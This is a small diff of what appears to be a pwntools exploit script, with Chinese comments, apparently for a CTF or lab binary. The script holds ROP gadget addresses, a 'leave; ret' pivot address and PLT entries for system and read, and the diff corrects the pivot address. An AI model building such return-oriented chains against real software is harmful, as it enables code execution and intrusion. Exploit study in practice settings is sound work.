@@ -18,7 +18,7 @@ SCRATCH = CMD + 0x90            # 链只用到 cmd+0x88，后面这截空着
 POP_RDI = 0x401186
 POP_RSI_R15 = 0x40118B
 POP_RDX = 0x401192
-LEAVE = 0x401469                 # run_command 结尾的 leave; ret
+LEAVE = 0x401512                 # run_command 结尾的 leave; ret
 SYSTEM = elf.plt['system']
 READ = elf.plt['read']
 
